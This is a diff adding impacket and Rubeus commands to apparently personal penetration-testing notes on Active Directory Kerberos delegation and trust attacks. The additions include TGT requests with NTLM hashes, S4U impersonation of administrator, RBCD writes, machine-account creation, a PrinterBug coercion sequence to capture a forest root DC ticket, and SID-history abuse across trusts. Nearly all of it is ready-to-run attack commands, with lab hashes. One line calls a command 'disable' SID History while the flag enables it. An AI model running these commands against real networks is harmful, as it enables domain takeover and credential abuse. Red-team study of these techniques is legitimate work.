@@ -410,7 +410,12 @@ kekeo # tgt::ask /user:websvC /domain:dollarcorp.moneycorp.local /rc4:cc098f204c
 .\Rubeus.exe asktgt /user:websvC /domain:corp /rc4:cc098f204c5887eaa8253e7c2749156f /opsec /nowrap
 .\Rubeus.exe asktgt /user:websvC /domain:corp /aes256:babf31e0d787aac5c9cc0ef38c51bab5a2d2ece608181fb5f1d492ea55f61f05 /opsec /nowrap
 ```
+* **impacket**:
 
+```
+impacket-getTGT corp.com/iissvc -hashes :12bb0b468b42c76d48a3a5ceb8ade2e9
+export KRB5CCNAME=iissvc.ccache
+```
 ##### S4U Request
 
 Once we have the TGT, we can request TGS with a S4U request.
@@ -433,6 +438,12 @@ Important to remember that the following command will request 2 tickets. The fir
 > **Note**: The delegation occurs not only for the specified service but for any service running under the same account. The is no validation for the SPN specified.
 
 > **Note**: The `altservice` will work if the SPN configured for constrained delegation **only uses the service and hostname** like `TIME/dc.corp.com` and not `MSSql/sqlserver.corp.com:1443`.
+
+* **impacket**:
+
+```
+impacket-getST -spn mssqlsvc/sql01.corp.com:1433 -impersonate administrator corp.com/iissvc -k -no-pass
+```
 
 ##### Inject TGS
 
@@ -539,6 +550,12 @@ Then perform the S4U.
 .\Rubeus.exe s4u /user:WKSTN-2$ /impersonateuser:administrator /msdsspn:cifs/dc-2.corp.local /ticket:<base64ticket> /nowrap
 ```
 
+* **impacket**:
+```
+impacket-rbcd -action write -delegate-to "BACKUP01$" -delegate-from "myComputer$" corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
+impacket-getST -spn cifs/backup01.corp.com -impersonate administrator 'corp.com/myComputer$:h4x'
+```
+
 > **Note**: Use `/altservice:cifs,host,http,wsman,rpcss` to obtain more TGS at the same time.
 
 Finally pass the ticket into a logon session for use.
@@ -585,6 +602,12 @@ Finally you can ask for a TGT.
 
 ```powershell
 .\Rubeus.exe asktgt /user:FakeComputer$ /aes256:7A79DCC14E6508DA9536CD949D857B54AE4E119162A865C40B3FFD46059F7044 /nowrap
+```
+
+* **impacket**:
+
+```
+impacket-addcomputer -computer-name 'myComputer$' -computer-pass 'h4x' corp.com/mary -hashes :942f15864b02fdee9f742616ea1eb778
 ```
 
 ## Linux Credential Cache
@@ -1044,7 +1067,21 @@ It can also bee possible with a `Diamond Ticket` and rubeus.
 .\Rubeus.exe diamond /tgtdeleg /ticketuser:Administrator /tickeruserid:500 /groups:512 /sids:S-1-5-21-560323961-2032768757-2425134131-512 /krbkey:390b2fdb13cc820d73ecf2dadddd4c9d76425d4c2156b89ac551efb9d591a8aa  /nowrap
 ```
 
-### SID Filtering (Defending)
+### PrinterBug in Forest Root
+
+If we have compromised a machine with unconstrained delegation, or `WriteProperty` over it, we can set the atribute `TRUSTED_FOR_DELEGATION` and use the printer bug technique to obtain the DC TGT of the forest root.
+
+Check more info in AD privesc:
+
+* [https://benjugat.github.io/hackingnotes/active-directory/domain-privesc/#unconstrained-delegation](https://benjugat.github.io/hackingnotes/active-directory/domain-privesc/#unconstrained-delegation)
+
+```powershell
+Rubeus.exe monitor /interval:5 /filteruser:RDC01$
+ls \\rdc01\pipe\spoolss
+.\SpoolSample.exe rdc01.moneycorp.com appsrv01.dollarcorp.moneycorp.com
+```
+
+### SID Filtering
 
 **SID Filtering** avoids attacks which abuses SID history attribute across forest trust.
 
@@ -1054,6 +1091,21 @@ Microsoft considers a forest and no the domain to be a security boundary so its 
 
 * ParentChild Trust -> Disabled
 * External Trust -> Enabled
+
+We can disable SID History in the target domain by connecting with the domain admin to the dc:
+
+```powershell
+netdom trust <current_domain> /d:<other_domain> /enablesidhistory:yes
+```
+
+By default, microsoft dictated that any SID with a RID less than 1000 will always be filtered regardless of the SID history Setting.
+
+So let's find a custom group which is member of an administrator group with a RID higher than 1000.
+
+```powershell
+Get-DomainGroupMember -Identity "Administrators" -Domain externalcorp.com
+```
+
 
 ### Selective Authentication (Defending)
 
